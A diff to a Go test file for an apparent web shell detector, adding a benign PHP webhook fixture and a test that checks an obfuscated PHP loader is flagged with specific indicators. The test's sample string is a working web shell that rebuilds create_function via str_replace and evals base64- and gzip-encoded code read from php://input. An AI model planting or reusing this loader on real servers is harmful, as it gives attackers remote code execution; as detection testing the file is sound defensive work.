@@ -589,6 +589,17 @@ echo Building project...
 dir /b src
 echo Build complete`,
 		},
+		{
+			rel: "var/www/html/api/webhook.php",
+			content: `<?php
+$raw = file_get_contents('php://input');
+$data = json_decode($raw, true);
+$title = 'Hello World Example';
+$slug = str_replace(' ', '-', strtolower($title));
+header('Content-Type: application/json');
+echo json_encode(['slug' => $slug, 'ok' => is_array($data)]);
+?>`,
+		},
 	}
 
 	for _, tc := range benignFiles {
@@ -600,6 +611,54 @@ echo Build complete`,
 		}
 		if len(res.Events) != 0 {
 			t.Errorf("anti-noise violation for %s: got %d events (%+v), want 0", tc.rel, len(res.Events), res.Events)
+		}
+	}
+}
+
+func TestPHPStrReplaceVariableFunctionLoader(t *testing.T) {
+	// Generic obfuscated PHP loader using str_replace to strip filler tokens,
+	// reconstruct create_function and a php://input + base64_decode + gzuncompress
+	// dispatcher, and invoke it via PHP variable-function syntax ($fn('', $body); $run();).
+	sample := `<?php
+$a = 'if(preg_match("/^A(.+)B/",file_get_contents("php://qxinput"),$m)){';
+$b = '@ob_start();@evqxal(@gzunqxcompress(@base64_qxdecode($m[1])));';
+$c = '$o=@ob_get_contents();@ob_end_clean();print($o);}';
+$fn = str_replace('qx', '', 'creaqxte_funqxction');
+$body = str_replace('qx', '', $a.$b.$c);
+$run = $fn('', $body);
+$run();
+?>`
+
+	res := AnalyzeContent("var/www/html/uploads/handler.php", []byte(sample))
+	if !res.Suspicious {
+		t.Fatalf("expected obfuscated PHP str_replace loader to be flagged as suspicious")
+	}
+	if res.EventType != model.EventWebShellFile {
+		t.Errorf("got EventType %q, want %q", res.EventType, model.EventWebShellFile)
+	}
+	if !res.DeobfuscationApplied {
+		t.Errorf("expected DeobfuscationApplied=true")
+	}
+	hasStage := false
+	for _, st := range res.DeobfuscationStages {
+		if st == "php_str_replace" {
+			hasStage = true
+		}
+	}
+	if !hasStage {
+		t.Errorf("expected php_str_replace in DeobfuscationStages, got %v", res.DeobfuscationStages)
+	}
+	wantInds := []string{"php_obfuscated_str_replace_loader", "php_dynamic_create_function", "php_input_stream_exec"}
+	for _, want := range wantInds {
+		found := false
+		for _, got := range res.Indicators {
+			if got == want {
+				found = true
+				break
+			}
+		}
+		if !found {
+			t.Errorf("missing indicator %q in %v", want, res.Indicators)
 		}
 	}
 }
